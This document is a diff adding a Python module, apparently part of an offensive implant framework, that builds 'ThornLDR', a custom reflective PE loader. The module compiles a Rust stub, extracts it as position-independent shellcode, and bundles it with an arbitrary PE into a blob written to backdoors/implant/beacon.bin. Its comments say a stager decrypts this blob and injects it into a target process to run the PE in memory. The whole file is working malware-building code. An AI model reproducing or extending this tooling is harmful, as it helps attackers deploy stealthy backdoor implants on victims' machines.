@@ -1,0 +1,175 @@
+# bab/loader.py — ThornLDR: custom reflective PE loader
+#
+# Replaces Donut as the PE→shellcode converter.  Produces a THORNLDR blob:
+#
+#   [0..8]   "THORNLDR" magic
+#   [8..12]  pe_offset  u32 LE  — byte offset from blob[0] to PE MZ header
+#   [12..16] pe_size    u32 LE  — raw PE file size
+#   [16..]   loader stub (.text of thornldr.exe, position-independent)
+#   [pe_offset..] raw PE bytes
+#
+# The stager decrypts the blob from the ZIP and injects it; the loader stub
+# runs inside the target process, maps the PE, and calls its entry point.
+
+import shutil
+import struct
+import subprocess
+from pathlib import Path
+
+from .config import ROOT, IMPLANT_OUT
+from .ui     import section, ok, err, info
+from .build  import run_cmd, CARGO_ENV, _find_cargo
+
+# ── Paths ─────────────────────────────────────────────────────────────────────
+LOADER_DIR    = ROOT / "loader"
+LOADER_EXE    = LOADER_DIR / "target" / "x86_64-pc-windows-gnu" / "release" / "thornldr.exe"
+CACHED_STUB   = ROOT / "tools" / "thornldr_stub.bin"
+
+MAGIC = b"THORNLDR"   # 8 bytes
+
+# ── objcopy detection ─────────────────────────────────────────────────────────
+def _find_objcopy() -> str | None:
+    for name in ["llvm-objcopy-19", "llvm-objcopy", "llvm-objcopy-18",
+                 "x86_64-w64-mingw32-objcopy", "objcopy"]:
+        found = shutil.which(name)
+        if found:
+            return found
+    return None
+
+# ── Compilation ───────────────────────────────────────────────────────────────
+def compile_thornldr() -> bool:
+    """Build the thornldr Rust crate and produce thornldr.exe."""
+    section("Compile ThornLDR stub")
+    if not LOADER_DIR.exists():
+        err(f"ThornLDR source not found: {LOADER_DIR}")
+        return False
+    try:
+        cargo = _find_cargo()
+    except FileNotFoundError as e:
+        err(str(e))
+        return False
+    if not run_cmd(
+        [cargo, "build", "--release", "--target=x86_64-pc-windows-gnu"],
+        cwd=LOADER_DIR, env=CARGO_ENV,
+    ):
+        err("ThornLDR compile failed.")
+        return False
+    if not LOADER_EXE.exists():
+        err(f"Expected EXE not found: {LOADER_EXE}")
+        return False
+    ok(f"thornldr.exe  ({LOADER_EXE.stat().st_size // 1024} KB)")
+    return True
+
+# ── .text extraction ──────────────────────────────────────────────────────────
+def extract_stub() -> bytes | None:
+    """Extract the .text section of thornldr.exe as raw bytes."""
+    section("Extract stub .text section")
+    objcopy = _find_objcopy()
+    if not objcopy:
+        err("objcopy not found — install llvm-objcopy or x86_64-w64-mingw32-binutils")
+        return None
+
+    stub_tmp = LOADER_DIR / "thornldr_stub.bin"
+    result   = subprocess.run(
+        [objcopy, "--only-section=.text", "--output-target=binary",
+         str(LOADER_EXE), str(stub_tmp)],
+        capture_output=True, text=True,
+    )
+    if result.returncode != 0:
+        err(f"objcopy failed:\n{result.stderr}")
+        return None
+
+    if not stub_tmp.exists() or stub_tmp.stat().st_size == 0:
+        err("objcopy produced an empty stub — check link.x linker script")
+        return None
+
+    stub = stub_tmp.read_bytes()
+
+    # Sanity check: first byte must be 0xE8 (CALL rel32 — the entry trampoline)
+    if stub[0] != 0xE8:
+        err(f"Unexpected stub entry byte 0x{stub[0]:02x} — expected 0xE8 (CALL).\n"
+            f"  loader_entry may not be first in .text. Check link.x.")
+        return None
+
+    # Cache for future builds
+    CACHED_STUB.parent.mkdir(parents=True, exist_ok=True)
+    CACHED_STUB.write_bytes(stub)
+    ok(f"Stub: {len(stub):,} bytes  (cached → tools/thornldr_stub.bin)")
+    return stub
+
+# ── Blob assembly ─────────────────────────────────────────────────────────────
+def assemble_blob(stub: bytes, pe_bytes: bytes) -> bytes:
+    """
+    Build the THORNLDR blob from the loader stub and raw PE bytes.
+
+    Layout:
+      THORNLDR (8) | pe_offset u32 | pe_size u32 | stub (padded to 16B) | PE
+    """
+    # Pad stub to 16-byte boundary so the PE starts on a nice alignment.
+    pad         = (16 - (len(stub) % 16)) % 16
+    stub_padded = stub + bytes(pad)
+
+    header_size = len(MAGIC) + 4 + 4          # magic + pe_offset + pe_size
+    pe_offset   = header_size + len(stub_padded)
+
+    blob  = MAGIC
+    blob += struct.pack("<I", pe_offset)
+    blob += struct.pack("<I", len(pe_bytes))
+    blob += stub_padded
+    blob += pe_bytes
+    return blob
+
+# ── Public entry point ────────────────────────────────────────────────────────
+def thornldr_implant(pe_path: Path) -> bool:
+    """
+    Convert a PE to a THORNLDR shellcode blob and write it to
+    backdoors/implant/beacon.bin.  Replaces donut_implant().
+    """
+    section("ThornLDR → shellcode")
+
+    if not pe_path.exists():
+        err(f"PE not found: {pe_path}")
+        return False
+
+    pe_bytes = pe_path.read_bytes()
+
+    # Validate MZ header
+    if pe_bytes[:2] != b"MZ":
+        err(f"Not a valid PE file: {pe_path}")
+        return False
+
+    # ── Resolve stub (cached or freshly compiled) ─────────────────────────────
+    stub = None
+    if CACHED_STUB.exists():
+        stub = CACHED_STUB.read_bytes()
+        info(f"Using cached stub  ({len(stub):,} bytes)")
+
+    if not stub:
+        if not compile_thornldr():
+            return False
+        stub = extract_stub()
+        if stub is None:
+            return False
+
+    # ── Assemble and write ────────────────────────────────────────────────────
+    blob = assemble_blob(stub, pe_bytes)
+
+    IMPLANT_OUT.mkdir(parents=True, exist_ok=True)
+    out = IMPLANT_OUT / "beacon.bin"
+    out.write_bytes(blob)
+
+    ok(f"backdoors/implant/beacon.bin  ({len(blob) // 1024} KB)")
+    info(f"  stub: {len(stub):,} B  |  PE: {len(pe_bytes):,} B  |  "
+         f"total: {len(blob):,} B")
+    return True
+
+def rebuild_stub() -> bool:
+    """Force recompile of the thornldr stub, bypassing the cache."""
+    section("Rebuild ThornLDR stub")
+    if CACHED_STUB.exists():
+        CACHED_STUB.unlink()
+        info("Cleared cached stub")
+    if not compile_thornldr():
+        return False
+    stub = extract_stub()
+    return stub is not None
